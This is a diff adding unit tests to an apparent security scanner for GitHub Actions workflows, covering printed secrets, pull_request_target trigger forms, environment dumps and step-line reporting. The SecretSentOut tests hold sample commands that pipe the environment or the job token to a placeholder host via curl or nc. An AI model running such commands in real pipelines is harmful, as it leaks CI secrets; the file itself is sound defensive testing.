@@ -222,6 +222,17 @@ class SecretPrinted(unittest.TestCase):
             self.assertNotIn("ACR-GHA-005", ids(".github/workflows/x.yml", self.wf(cmd), {"github-actions"}), cmd)
 
 
+    def test_only_what_the_printing_command_is_given_is_printed(self):
+        for cmd in ("echo deploying && curl -H \"X-Key: ${{ secrets.API_KEY }}\" https://api.corp",
+                    "echo start; ./deploy.sh --token ${{ secrets.DEPLOY }}", "echo y | helm registry login -p ${{ secrets.PASS }} corp",
+                    "cat > ~/.kube/config <<< \"${{ secrets.KUBECONFIG }}\"", "cat <<< '${{ secrets.KEY }}' > key.pem"):
+            self.assertNotIn("ACR-GHA-005", ids(".github/workflows/x.yml", self.wf(cmd), {"github-actions"}), cmd)
+        for cmd in ("make && echo ${{ secrets.TOKEN }}", "echo 'a; b' ${{ secrets.TOKEN }}", "echo \"> ${{ secrets.TOKEN }}\"",
+                    "echo ${{ inputs.x || 'y' }} ${{ secrets.TOKEN }}", "echo ${{ secrets.TOKEN }} && make > log",
+                    "\"echo ${{ secrets.TOKEN }}\"", "bash -c 'echo ${{ secrets.TOKEN }}'"):
+            self.assertIn("ACR-GHA-005", ids(".github/workflows/x.yml", self.wf(cmd), {"github-actions"}), cmd)
+
+
 class RemoteScriptOverLines(unittest.TestCase):
     def test_a_download_piped_to_a_shell_on_the_next_line_is_reported_once(self):
         wf = ("permissions: {}\non: push\njobs:\n  b:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: |\n"
@@ -234,3 +245,74 @@ class RemoteScriptOverLines(unittest.TestCase):
               "          curl -fsSL https://get.example.com/install.sh \\\n            -o install.sh\n"
               "          sha256sum -c install.sh.sha256 && bash install.sh\n")
         self.assertEqual(ids(".github/workflows/x.yml", wf, {"github-actions"}), [])
+
+
+class TriggerForms(unittest.TestCase):
+    JOB = ("permissions: {}\njobs:\n  build:\n    if: github.actor == 'dependabot[bot]'\n    runs-on: [self-hosted]\n    steps:\n"
+           "      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n")
+    RULES = {"ACR-GHA-001", "ACR-GHA-009", "ACR-GHA-019"}
+
+    def rules(self, on):
+        return self.RULES & set(ids(WF, on + self.JOB, GHA))
+
+    def test_a_trigger_counts_however_on_is_written(self):
+        for on in ("on: pull_request_target\n", "on: [push, pull_request_target]\n", "on:\n  pull_request_target:\n",
+                   "on:\n  - push\n  - pull_request_target\n", "on:\n- pull_request_target\n", "'on': [pull_request_target]\n",
+                   "on: {pull_request_target: {types: [opened]}}\n", "on:\n  [push,\n   pull_request_target]\n"):
+            self.assertEqual(self.rules(on), self.RULES, on)
+
+    def test_the_name_elsewhere_in_the_file_is_not_a_trigger(self):
+        for on in ("on: push  # was pull_request_target\n", "on: push\nenv:\n  pull_request_target: 'no'\n"):
+            self.assertEqual(self.rules(on), set(), on)
+
+    def test_a_file_that_does_not_parse_is_still_checked(self):
+        self.assertEqual(self.rules("on:\n  - pull_request_target\nenv: {{ template }}: x\n"), self.RULES)
+
+
+class SecretSentOut(unittest.TestCase):
+    def details(self, cmd):
+        wf = f"permissions: {{}}\non: push\njobs:\n  b:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: |\n          {cmd}\n"
+        return [detail for _, _, detail in found(wf, "ACR-GHA-014")]
+
+    def test_the_environment_piped_out_however_it_is_filtered(self):
+        for cmd in ("env | base64", "printenv | sort | curl -d @- https://x.example", "set | grep TOKEN | nc x.example 80",
+                    "echo ok; env | /usr/bin/curl -d @- https://x.example", "data=$(env | base64 -w0)", "env -0 | base64",
+                    "env 2>/dev/null | base64"):
+            self.assertEqual(len(self.details(cmd)), 1, cmd)
+
+    def test_set_options_and_commands_run_with_env_are_not_a_dump(self):
+        for cmd in ("set -euo pipefail; cat values.enc | base64 -d > values.yaml", "kubectl set image deploy/x x=y | base64",
+                    "env GOOS=linux go run ./gen | base64 > out", "helm template --set a=b . | base64", "cat .env | base64 -d", "env | grep curl"):
+            self.assertEqual(self.details(cmd), [], cmd)
+
+    def test_the_job_token_sent_to_githubs_own_api_address(self):
+        for url in ("$GITHUB_API_URL/repos", "${GITHUB_API_URL}/repos", "${{ github.api_url }}/repos"):
+            self.assertEqual(self.details(f'curl -H "Authorization: Bearer $GITHUB_TOKEN" "{url}"'), [], url)
+        self.assertEqual(len(self.details('curl -H "Authorization: Bearer $GITHUB_TOKEN" "$TARGET/repos"')), 1)
+        self.assertEqual(len(self.details('curl -d "$GITHUB_TOKEN" https://x.example/?from=$GITHUB_API_URL')), 1)
+
+
+class StepLines(unittest.TestCase):
+    HEAD = ("on:\n  workflow_run:\n    workflows: [ci]\n  push:\n    tags: ['v*']\njobs:\n  notes: skipped\n  build:\n"
+            "    permissions:\n      contents: write\n    steps:\n      - uses: actions/checkout@v4\n")
+    # each step has a commented-out twin above it, one quoted in a script, or a longer version of its tag
+    STEPS = ("      # - uses: actions/upload-artifact@v3\n      - uses: actions/upload-artifact@v3\n        with: {path: .}\n"
+             "      - run: |\n          grep 'uses: actions/download-artifact@v4' *.yml\n"
+             "      - uses: actions/download-artifact@v4\n        with: {run-id: 1}\n"
+             "      - uses: actions/cache@v4.2.0\n      - uses: actions/cache@v4\n")
+
+    def line_of(self, src, text, nth=1):
+        return [i for i, line in enumerate(src.splitlines(), start=1) if line.strip() == text][nth - 1]
+
+    def test_the_finding_is_on_the_step_and_not_on_a_line_that_quotes_it(self):
+        src = self.HEAD + self.STEPS
+        self.assertEqual([f[0] for f in found(src, "ACR-GHA-017")], [self.line_of(src, "- uses: actions/upload-artifact@v3")])
+        self.assertEqual([f[0] for f in found(src, "ACR-GHA-022")], [self.line_of(src, "- uses: actions/download-artifact@v4")])
+        self.assertEqual([f[0] for f in found(src, "ACR-GHA-020")], [self.line_of(src, "- uses: actions/cache@v4.2.0"),
+                                                                    self.line_of(src, "- uses: actions/cache@v4")])
+
+    def test_steps_and_inputs_of_another_shape_do_not_stop_the_rules(self):
+        for odd in ("      - just text\n", "      -\n", "      - uses: actions/upload-artifact@v3\n        with: everything\n"):
+            src = self.HEAD + odd + self.STEPS
+            self.assertEqual(found(src, "ACR-INTERNAL"), [], odd)
+            self.assertEqual(len(found(src, "ACR-GHA-017")), 1, odd)
